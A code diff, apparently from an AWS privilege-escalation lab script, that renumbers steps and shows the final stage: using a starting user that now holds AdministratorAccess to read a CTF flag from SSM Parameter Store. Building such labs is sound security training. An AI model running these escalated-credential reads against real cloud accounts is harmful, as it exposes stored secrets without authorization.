@@ -310,16 +310,14 @@ echo "Waiting 15 seconds for IAM policy propagation..."
 sleep 15
 echo -e "${GREEN}✓ Policy changes should now be effective${NC}\n"
 
-# Escalation is proven by the CTF flag capture step below
-echo -e "${YELLOW}Step 10: Escalation is proven by the CTF flag capture step${NC}"
 use_starting_creds
 echo ""
 
 # [EXPLOIT]
-# Step 11: Capture the CTF flag
+# Step 10: Capture the CTF flag
 # Starting user now has AdministratorAccess attached via the Jupyter terminal step.
 use_starting_creds
-echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/sagemaker-004-to-admin"
 show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name $FLAG_PARAM_NAME --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
